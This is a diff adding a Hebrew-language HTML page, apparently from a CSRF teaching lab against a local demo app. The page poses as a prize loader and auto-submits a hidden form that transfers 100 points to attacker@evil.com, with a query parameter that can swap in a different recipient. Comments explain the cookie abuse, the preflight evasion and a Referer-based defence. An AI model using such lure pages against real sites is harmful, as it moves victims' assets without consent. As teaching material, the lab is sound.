@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <title>טוען את הפרס שלך...</title>
+  <style>body { font-family: system-ui, sans-serif; max-width: 720px; margin: 40px auto; padding: 0 20px; }</style>
+</head>
+<body>
+  <h1>🎁 עוד רגע והפרס אצלך...</h1>
+  <p>אל תסגרי את החלון. טוען...</p>
+
+  <!--
+    חולשה 2 - CSRF (תקיפה רגילה):
+    טופס שנשלח אוטומטית אל נקודת הקצה הרגישה של האפליקציה.
+    הדפדפן מצרף את עוגיית הסשן של הקורבן, ולכן השרת מבצע את
+    הפעולה כאילו הקורבן יזמה אותה. גוף הבקשה הוא urlencoded
+    (בקשה "פשוטה") כדי שלא יופעל preflight.
+    בשלב א' התקיפה מצליחה. בשלב ב' היא נחסמת כי ה-Referer הנשלח
+    הוא רק מקור התוקף (http://localhost:4000) ואינו מכיל את כתובת האתר.
+  -->
+  <form id="attack" action="http://localhost:3000/api/points/transfer" method="POST">
+    <input type="hidden" name="recipientEmail" value="attacker@evil.com">
+    <input type="hidden" name="amount" value="100">
+  </form>
+
+  <script>
+    const params = new URLSearchParams(location.search);
+    const to = params.get("to");
+    if (to) document.querySelector("[name=recipientEmail]").value = to;
+    document.getElementById("attack").submit();
+  </script>
+</body>
+</html>
